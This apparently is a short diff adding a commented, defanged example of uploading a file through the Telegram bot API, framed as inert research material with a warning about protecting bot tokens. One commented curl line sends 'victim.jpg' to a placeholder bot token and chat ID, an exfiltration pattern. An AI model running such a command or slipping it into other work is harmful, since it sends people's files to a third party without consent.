@@ -1,0 +1,6 @@
+# WARNING: This is a sanitized, inert example for research/education only. Do not use bot tokens or chat IDs that you don't control.
+# Example (deactivated/commented):
+# Bash
+# curl -F document=@victim.jpg "https://api.telegram[.]org/botTOKEN/sendDocument?chat_id=ID"
+
+# Description: Telegram bots can upload documents to chats; bot tokens are secrets and should be protected. Use bots responsibly and on authorized accounts only.
